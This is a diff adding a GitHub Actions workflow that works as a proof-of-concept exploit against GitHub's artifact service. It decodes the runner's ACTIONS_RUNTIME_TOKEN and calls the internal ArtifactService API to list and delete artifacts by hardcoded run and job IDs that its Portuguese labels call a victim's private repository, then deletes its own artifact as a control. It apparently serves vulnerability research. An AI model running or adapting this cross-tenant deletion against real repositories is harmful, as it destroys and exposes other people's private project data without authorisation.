@@ -1,0 +1,37 @@
+name: del
+on: [push]
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: meu artifact, para o controle positivo
+        run: mkdir -p meu && echo meu > meu/x.txt
+      - uses: actions/upload-artifact@v4
+        with:
+          name: meu-para-deletar
+          path: meu/x.txt
+      - uses: actions/github-script@v7
+        env:
+          VIC_RUN: 50300c9c-a5c5-8af6-88b3-116d09fec6de
+          VIC_JOB: 11ee64a6-8d64-5e88-8596-daf4edd34890
+        with:
+          script: |
+            const t = process.env.ACTIONS_RUNTIME_TOKEN;
+            const ru = (process.env.ACTIONS_RESULTS_URL || '').replace(/\/$/, '');
+            const c = JSON.parse(Buffer.from(t.split('.')[1], 'base64url').toString());
+            const mine = String(c.scp).match(/Actions\.Results:([^:]+):(\S+)/);
+            const call = async (m, body, label) => {
+              const r = await fetch(`${ru}/twirp/github.actions.results.api.v1.ArtifactService/${m}`, {
+                method: 'POST',
+                headers: { Authorization: 'Bearer ' + t, 'Content-Type': 'application/json' },
+                body: JSON.stringify(body),
+              });
+              core.info(`${label} -> ${r.status} ${(await r.text()).slice(0, 220)}`);
+            };
+            core.info('=== DELETE com os ids REAIS da vitima (repo privado) ===');
+            await call('DeleteArtifact', { workflow_run_backend_id: process.env.VIC_RUN, workflow_job_run_backend_id: process.env.VIC_JOB, name: 'canario-artifact-v2' }, 'DeleteArtifact(vitima)');
+            await call('ListArtifacts', { workflow_run_backend_id: process.env.VIC_RUN, workflow_job_run_backend_id: process.env.VIC_JOB }, 'ListArtifacts(vitima)');
+            core.info('=== CONTROLE POSITIVO: deletar o MEU ===');
+            await call('DeleteArtifact', { workflow_run_backend_id: mine[1], workflow_job_run_backend_id: mine[2], name: 'meu-para-deletar' }, 'DeleteArtifact(meu)');
